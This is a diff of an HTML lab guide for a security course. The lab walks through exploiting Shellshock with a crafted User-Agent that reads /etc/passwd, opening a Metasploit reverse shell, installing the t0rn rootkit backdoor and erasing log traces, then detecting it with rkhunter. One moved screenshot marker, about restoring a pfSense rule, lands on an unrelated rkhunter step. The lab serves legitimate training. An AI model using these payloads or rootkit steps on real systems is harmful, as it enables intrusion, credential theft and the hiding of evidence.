@@ -335,7 +335,6 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 </div>
 <div class="step"><p><span class="snum">4</span> In the Terminal, enter the command below. When prompted, enter the password NDGlabpass123!.</p>
 <div class="code-block"><span class="pr">sysadmin@seconion:~$</span> sudo docker run --rm -it -p 4444:80 vulnerables/cve-2014-6271</div>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Rootkit installed.</span> the <code class='inl'>./t0rn</code> output (and <code class='inl'>ls</code> no longer behaving).</span></div>
 </div>
 <div class="step"><p><span class="snum">5</span> Ignore the apache2 message.</p>
 <div class="callout tip"><span class="tag">[NOTE]</span> If your docker brings you back to the bash, please try restarting your VM and run the command again.</div>
@@ -348,7 +347,6 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 <div class="step"><p><span class="snum">8</span> Click the Web Browser icon located in the top menu bar.</p>
 </div>
 <div class="step"><p><span class="snum">9</span> Once the Web Browser opens, go to pfSense on address http://203.0.113.1, then sign in using username sysadmin and password NDGlabpass123!</p>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Perimeter restored.</span> the pfSense rule re-enabled and changes applied.</span></div>
 </div>
 <div class="step"><p><span class="snum">10</span> Once logged in, click to go to Firewall &gt; Rules.</p>
 </div>
@@ -368,8 +366,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 <div class="step"><p><span class="snum">17</span> Allow the tool to load. A new pop-up will be shown; respond by selecting OK.</p>
 </div>
 <div class="step"><p><span class="snum">18</span> Another window opens, and we are going to edit the User-Agent value field. Delete everything that is in the Value column field for User-Agent, then type the string below as the malicious User-Agent. Then click OK to proceed. () {:; }; echo; echo; /bin/bash -c 'cat /etc/passwd'</p>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Shellshock confirmed.</span> the server returning /etc/passwd via the crafted User-Agent header.</span></div>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Shellshock confirmed.</span> the server returning /etc/passwd via the crafted User-Agent header.</span></div></div>
 <div class="step"><p><span class="snum">19</span> If successful, you should see the content of the passwd file has been pulled from the SecOnion machine. We now successfully exploited the Shellshock vulnerability.</p>
 </div>
 </div>
@@ -398,8 +395,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 <div class="code-block"><span class="pr">msf6&gt;</span> set payload payload/linux/x64/shell_reverse_tcp</div>
 </div>
 <div class="step"><p><span class="snum">9</span> Next, type exploit to execute and attack the victim machine. Wait a couple of seconds; when it almost feels like the computer freezes, you can start typing in whoami and pwd to execute commands on the victim system.</p>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Shell gained.</span> the Metasploit session with <code class='inl'>whoami</code>/<code class='inl'>pwd</code> on 192.168.0.6.</span></div>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Shell gained.</span> the Metasploit session with <code class='inl'>whoami</code>/<code class='inl'>pwd</code> on 192.168.0.6.</span></div></div>
 <div class="step"><p><span class="snum">10</span> You successfully gain access to the victim system. You can test other Linux commands that you know. Once you finish your testing, type exit to get out of the reverse shell.</p>
 </div>
 <div class="step"><p><span class="snum">11</span> Type exit again to exit out of the msfconsole. Leave the Terminal window open, and proceed to the next step.</p>
@@ -420,7 +416,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 </div>
 <div class="step"><p><span class="snum">6</span> Now, we are going to create a backdoor by using the tornkit. Type the command below; we are going to listen on port 4444. When prompted for the password, type kali.</p>
 <div class="code-block"><span class="pr">kali@kali$</span> sudo ./t0rn vuln 4444</div>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Rootkit installed.</span> the <code class='inl'>./t0rn</code> output (and <code class='inl'>ls</code> no longer behaving).</span></div></div>
 <div class="step"><p><span class="snum">7</span> Leave the Terminal shell open to complete the next task.</p>
 </div>
 </div>
@@ -428,8 +424,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 <div class="step"><p><span class="snum">1</span> After successfully creating the backdoor, we noticed that the ls command no longer works.</p>
 </div>
 <div class="step"><p><span class="snum">2</span> When the ls command is no longer useful, tornkit could hide its secret directories. Let's directly head to the hidden directory created by the tornkit. Type cd /usr/src/.puta to go to the hidden directory.</p>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Hiding spot.</span> a listing of a hidden directory such as <code class='inl'>/usr/src/.puta</code>.</span></div>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Hiding spot.</span> a listing of a hidden directory such as <code class='inl'>/usr/src/.puta</code>.</span></div></div>
 <div class="step"><p><span class="snum">3</span> As an attacker, we would want to clean our tracks. While in the hidden directory, type./t0rnsb root to clean the tracks.</p>
 <div class="callout tip"><span class="tag">[NOTE]</span> The t0rnsb deletes lines that match a specific string from the system log files.</div>
 </div>
@@ -444,8 +439,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 </div>
 <div class="step"><p><span class="snum">2</span> Run the rkhunter to check for rootkits, backdoors, and possible exploits.</p>
 <div class="code-block"><span class="pr">kali@kali$</span> sudo rkhunter --check</div>
-<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Rootkit detected.</span> the <code class='inl'>rkhunter --check</code> warning lines.</span></div>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Rootkit detected.</span> the <code class='inl'>rkhunter --check</code> warning lines.</span></div></div>
 <div class="step"><p><span class="snum">3</span> You will see a few prompts with a Warning, but most of them are OK. When prompted, press the Enter key to continue.</p>
 </div>
 <div class="step"><p><span class="snum">4</span> The rkhunter will continue to find possible rootkits. Notice the T0rn Rootkit is marked as Warning. When prompted, press Enter to continue.</p>
@@ -453,7 +447,7 @@ html[data-present="on"][data-pm-index="0"] .container > .callout{display:block!i
 <div class="step"><p><span class="snum">5</span> Additional checks are performed; press Enter again to continue.</p>
 </div>
 <div class="step"><p><span class="snum">6</span> In this step, rkhunter will check the network interfaces. When prompted, press Enter to continue.</p>
-</div>
+<div class="shot-mark"><span class="cam">📸</span><span><b>Screenshot for your report:</b> <span class="shot">Perimeter restored.</span> the pfSense rule re-enabled and changes applied.</span></div></div>
 <div class="step"><p><span class="snum">7</span> When it finishes, a summary report will be presented to the user. Review the report.</p>
 </div>
 <div class="step"><p><span class="snum">8</span> Kali also has another rootkit check named chkrootkit. Try it by running the sudo chkrootkit command in the Terminal. Compare the results with rkhunter.</p>
